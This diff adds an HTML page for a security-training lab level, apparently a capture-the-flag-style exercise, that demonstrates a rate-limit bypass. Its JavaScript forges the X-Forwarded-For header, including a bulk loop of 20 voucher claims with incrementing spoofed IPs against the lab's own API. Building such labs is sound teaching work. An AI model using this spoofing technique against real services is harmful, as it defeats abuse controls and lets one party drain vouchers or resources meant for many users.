@@ -1,0 +1,299 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Level 9 - Rate Limit Bypass</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { font-family: monospace; background: #0d0d0d; color: #e0e0e0; }
+    header { background: #111; border-bottom: 1px solid #333; padding: 12px 24px; display: flex; justify-content: space-between; }
+    header a { color: #00ff88; text-decoration: none; font-size: 0.85rem; }
+    .container { max-width: 900px; margin: 0 auto; padding: 24px 16px; }
+    h2 { color: #00ff88; margin-bottom: 8px; }
+    .subtitle { color: #666; margin-bottom: 24px; font-size: 0.85rem; }
+    .panel { background: #1a1a1a; border: 1px solid #333; border-radius: 6px; padding: 20px; margin-bottom: 16px; }
+    .panel h3 { color: #fff; margin-bottom: 12px; font-size: 0.95rem; }
+    label { display: block; margin-bottom: 4px; color: #aaa; font-size: 0.82rem; }
+    input, select, textarea { width: 100%; background: #111; border: 1px solid #333; color: #fff; padding: 8px; border-radius: 4px; margin-bottom: 12px; font-family: monospace; font-size: 0.9rem; }
+    .btn { background: #00ff88; color: #000; border: none; padding: 8px 18px; border-radius: 4px; cursor: pointer; font-family: monospace; font-weight: bold; }
+    .btn:hover { background: #00cc70; }
+    .btn-red { background: #ff4444; color: #fff; }
+    .btn-purple { background: #cc44ff; color: #fff; }
+    .console { background: #0a0a0a; border: 1px solid #222; border-radius: 4px; padding: 14px; font-size: 0.78rem; color: #aaa; white-space: pre-wrap; min-height: 80px; max-height: 300px; overflow-y: auto; margin-top: 12px; }
+    .hint { background: #111; border-left: 3px solid #ffaa00; padding: 10px 14px; margin-bottom: 16px; font-size: 0.82rem; color: #ffaa00; }
+    .flag { background: #001a0d; border: 1px solid #00ff88; border-radius: 4px; padding: 10px; color: #00ff88; font-weight: bold; margin-top: 8px; }
+    .grid2 { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; }
+    .progress-bar { height: 8px; background: #222; border-radius: 4px; margin: 8px 0 12px; overflow: hidden; }
+    .progress-fill { height: 100%; background: #00ff88; width: 0%; transition: width 0.2s; }
+    .voucher-chip { display: inline-block; background: #001a0d; border: 1px solid #00ff88; border-radius: 3px; padding: 3px 8px; font-size: 0.75rem; color: #00ff88; margin: 2px; }
+    table { width: 100%; border-collapse: collapse; font-size: 0.8rem; margin-top: 8px; }
+    th { background: #111; color: #aaa; padding: 8px; text-align: left; border-bottom: 1px solid #333; }
+    td { padding: 7px 8px; border-bottom: 1px solid #222; color: #e0e0e0; }
+    tr:hover td { background: #111; }
+  </style>
+</head>
+<body>
+
+<header>
+  <span style="color:#00ff88; font-weight:bold;">Level 9 — Rate Limit Bypass</span>
+  <a href="index.html">← Lab Home</a>
+</header>
+
+<div class="container">
+  <h2>Level 9 — Rate Limit Bypass</h2>
+  <p class="subtitle">The server rate-limits voucher claims by IP. But it trusts a header you can forge.</p>
+
+  <div class="hint">
+    The rate limiter tracks your IP. But it trusts a header you can set yourself.
+    Try setting X-Forwarded-For to a different IP with each request — the server may use that instead of your real IP.
+  </div>
+
+  <!-- Voucher Pool -->
+  <div class="panel">
+    <h3>Voucher Pool</h3>
+    <p style="color:#aaa; font-size:0.82rem; margin-bottom:12px;">Shows available voucher count and sample codes.</p>
+    <button class="btn" onclick="loadVouchers()">GET /api/level9/vouchers</button>
+    <div id="voucher-display" style="margin-top:12px;"></div>
+    <div class="console" id="console-vouchers">// Click to load voucher pool</div>
+  </div>
+
+  <!-- Normal Claim -->
+  <div class="panel">
+    <h3>Normal Claim (Your Real IP)</h3>
+    <p style="color:#aaa; font-size:0.82rem; margin-bottom:12px;">
+      Claims a voucher with no IP spoofing. You'll be rate-limited after 1–2 claims.
+    </p>
+    <button class="btn" onclick="normalClaim()">POST /api/level9/claim-voucher (real IP)</button>
+    <div class="console" id="console-normal">// Normal claim response</div>
+  </div>
+
+  <!-- IP Spoofing Attack -->
+  <div class="panel">
+    <h3>IP Spoofing Attack</h3>
+    <p style="color:#aaa; font-size:0.82rem; margin-bottom:12px;">
+      Sends X-Forwarded-For header with a custom or auto-incremented IP, bypassing the rate limiter.
+    </p>
+    <div class="grid2">
+      <div>
+        <label>X-Forwarded-For value:</label>
+        <input type="text" id="spoof-ip" placeholder="e.g. 10.0.0.1" value="10.0.0.1" />
+      </div>
+      <div style="display:flex; align-items:flex-end; padding-bottom:12px;">
+        <button class="btn btn-red" onclick="claimSpoofed()" style="width:100%;">Claim with Spoofed IP</button>
+      </div>
+    </div>
+
+    <hr style="border-color:#222; margin-bottom:16px;" />
+
+    <p style="color:#aaa; font-size:0.82rem; margin-bottom:10px;">
+      Bulk mode: loops 20 times, incrementing the spoofed IP each request (10.0.0.1, 10.0.0.2, ...).
+    </p>
+    <div class="progress-bar"><div class="progress-fill" id="bulk-progress"></div></div>
+    <div id="bulk-summary" style="font-size:0.8rem; color:#aaa; margin-bottom:8px;"></div>
+    <button class="btn btn-red" onclick="bulkClaim()">Bulk Claim — Auto-increment IP (20x)</button>
+    <div class="console" id="console-spoof">// Spoofed IP claim results</div>
+  </div>
+
+  <!-- Leaderboard -->
+  <div class="panel">
+    <h3>Leaderboard</h3>
+    <button class="btn" onclick="loadLeaderboard()">GET /api/level9/leaderboard</button>
+    <div id="leaderboard-table" style="margin-top:12px;"></div>
+    <div class="console" id="console-leaderboard">// Leaderboard data</div>
+  </div>
+
+  <!-- Instructions -->
+  <div class="panel">
+    <h3>Instructions</h3>
+    <button class="btn" onclick="loadInstructions()">GET /api/level9/instructions</button>
+    <div class="console" id="console-instructions">// Server-side instructions</div>
+  </div>
+
+</div>
+
+<script>
+  const token = localStorage.getItem('token');
+
+  function authHeaders(extra) {
+    return Object.assign({ 'Authorization': `Bearer ${token}`, 'Content-Type': 'application/json' }, extra || {});
+  }
+
+  function safeJSON(text) {
+    try { return JSON.parse(text); } catch { return text; }
+  }
+
+  function log(id, text) {
+    document.getElementById(id).textContent = text;
+  }
+
+  function handle401(consoleId, status) {
+    if (status === 401 || status === 403) {
+      log(consoleId, `[${status}] Unauthorized. Please log in via the Lab Home first.`);
+      return true;
+    }
+    return false;
+  }
+
+  // -------------------------------------------------------
+  // Voucher Pool
+  // -------------------------------------------------------
+  async function loadVouchers() {
+    log('console-vouchers', '[...] GET /api/level9/vouchers');
+    try {
+      const res  = await fetch('/api/level9/vouchers', { headers: authHeaders() });
+      const data = safeJSON(await res.text());
+      if (handle401('console-vouchers', res.status)) return;
+
+      const display = document.getElementById('voucher-display');
+      if (data.count !== undefined) {
+        display.innerHTML = `<p style="color:#aaa; font-size:0.82rem; margin-bottom:8px;">Available: <strong style="color:#00ff88;">${data.count}</strong> vouchers</p>`;
+        if (data.samples && Array.isArray(data.samples)) {
+          display.innerHTML += data.samples.map(v => `<span class="voucher-chip">${v}</span>`).join('');
+        }
+      }
+      log('console-vouchers', '[OK] ' + JSON.stringify(data, null, 2));
+    } catch (e) {
+      log('console-vouchers', '[ERROR] ' + e.message);
+    }
+  }
+
+  // -------------------------------------------------------
+  // Normal Claim
+  // -------------------------------------------------------
+  async function normalClaim() {
+    log('console-normal', '[...] POST /api/level9/claim-voucher (no spoofing)');
+    try {
+      const t0  = performance.now();
+      const res = await fetch('/api/level9/claim-voucher', {
+        method: 'POST',
+        headers: authHeaders()
+      });
+      const ms   = (performance.now() - t0).toFixed(0);
+      const data = safeJSON(await res.text());
+      if (handle401('console-normal', res.status)) return;
+      log('console-normal', `[${res.status}] ${ms}ms\n` + JSON.stringify(data, null, 2));
+    } catch (e) {
+      log('console-normal', '[ERROR] ' + e.message);
+    }
+  }
+
+  // -------------------------------------------------------
+  // Claim with Spoofed IP
+  // -------------------------------------------------------
+  async function claimSpoofed() {
+    const ip = document.getElementById('spoof-ip').value.trim() || '10.0.0.99';
+    log('console-spoof', `[...] POST /api/level9/claim-voucher with X-Forwarded-For: ${ip}`);
+    try {
+      const t0  = performance.now();
+      const res = await fetch('/api/level9/claim-voucher', {
+        method: 'POST',
+        headers: authHeaders({ 'X-Forwarded-For': ip })
+      });
+      const ms   = (performance.now() - t0).toFixed(0);
+      const data = safeJSON(await res.text());
+      if (handle401('console-spoof', res.status)) return;
+      log('console-spoof', `[${res.status}] ${ms}ms | IP: ${ip}\n` + JSON.stringify(data, null, 2));
+    } catch (e) {
+      log('console-spoof', '[ERROR] ' + e.message);
+    }
+  }
+
+  // -------------------------------------------------------
+  // Bulk Claim — sequential with incrementing IPs
+  // -------------------------------------------------------
+  async function bulkClaim() {
+    const total   = 20;
+    const progress = document.getElementById('bulk-progress');
+    const summary  = document.getElementById('bulk-summary');
+    const consoleEl = document.getElementById('console-spoof');
+
+    consoleEl.textContent = `[BULK] Starting ${total} sequential claims with incrementing IPs...\n`;
+    summary.textContent   = 'Running...';
+
+    let successCount = 0;
+    let lines = '';
+
+    for (let i = 1; i <= total; i++) {
+      const ip  = `10.0.0.${i}`;
+      const t0  = performance.now();
+
+      try {
+        const res  = await fetch('/api/level9/claim-voucher', {
+          method: 'POST',
+          headers: authHeaders({ 'X-Forwarded-For': ip })
+        });
+        const ms   = (performance.now() - t0).toFixed(0);
+        const data = safeJSON(await res.text());
+        const ok   = res.status === 200 || res.status === 201;
+        if (ok) successCount++;
+        const dataStr = typeof data === 'object' ? JSON.stringify(data) : data;
+        lines += `[${String(i).padStart(2)}] IP: ${ip.padEnd(12)} [${res.status}] ${ms}ms — ${dataStr}\n`;
+      } catch (e) {
+        lines += `[${String(i).padStart(2)}] IP: ${ip.padEnd(12)} [ERR] ${e.message}\n`;
+      }
+
+      progress.style.width = ((i / total) * 100) + '%';
+      consoleEl.textContent = `[BULK] ${i}/${total} complete\n${'─'.repeat(60)}\n` + lines;
+      consoleEl.scrollTop   = consoleEl.scrollHeight;
+      summary.textContent   = `Progress: ${i}/${total}`;
+    }
+
+    const footer = `\n${'─'.repeat(60)}\nDone. ${successCount}/${total} successful claims.\n`;
+    if (successCount > 1) {
+      lines += footer + `\n*** Rate limit bypassed! Claimed ${successCount} vouchers. ***\n`;
+    } else {
+      lines += footer;
+    }
+    consoleEl.textContent = `[BULK COMPLETE]\n${'─'.repeat(60)}\n` + lines;
+    summary.textContent   = `Done: ${successCount}/${total} successful`;
+  }
+
+  // -------------------------------------------------------
+  // Leaderboard
+  // -------------------------------------------------------
+  async function loadLeaderboard() {
+    log('console-leaderboard', '[...] GET /api/level9/leaderboard');
+    try {
+      const res  = await fetch('/api/level9/leaderboard', { headers: authHeaders() });
+      const data = safeJSON(await res.text());
+      if (handle401('console-leaderboard', res.status)) return;
+
+      const tableDiv = document.getElementById('leaderboard-table');
+      const rows     = Array.isArray(data) ? data : (data.leaderboard || data.entries || []);
+
+      if (rows.length > 0) {
+        const cols = Object.keys(rows[0]);
+        tableDiv.innerHTML = `<table>
+          <thead><tr>${cols.map(c => `<th>${c}</th>`).join('')}</tr></thead>
+          <tbody>${rows.map(r => `<tr>${cols.map(c => `<td>${r[c] !== undefined ? r[c] : '—'}</td>`).join('')}</tr>`).join('')}</tbody>
+        </table>`;
+      }
+
+      log('console-leaderboard', '[OK] ' + JSON.stringify(data, null, 2));
+    } catch (e) {
+      log('console-leaderboard', '[ERROR] ' + e.message);
+    }
+  }
+
+  // -------------------------------------------------------
+  // Instructions
+  // -------------------------------------------------------
+  async function loadInstructions() {
+    log('console-instructions', '[...] GET /api/level9/instructions');
+    try {
+      const res  = await fetch('/api/level9/instructions', { headers: authHeaders() });
+      const data = safeJSON(await res.text());
+      if (handle401('console-instructions', res.status)) return;
+      log('console-instructions', typeof data === 'object' ? JSON.stringify(data, null, 2) : data);
+    } catch (e) {
+      log('console-instructions', '[ERROR] ' + e.message);
+    }
+  }
+
+  // Auto-load on start
+  loadVouchers();
+</script>
+
+</body>
+</html>
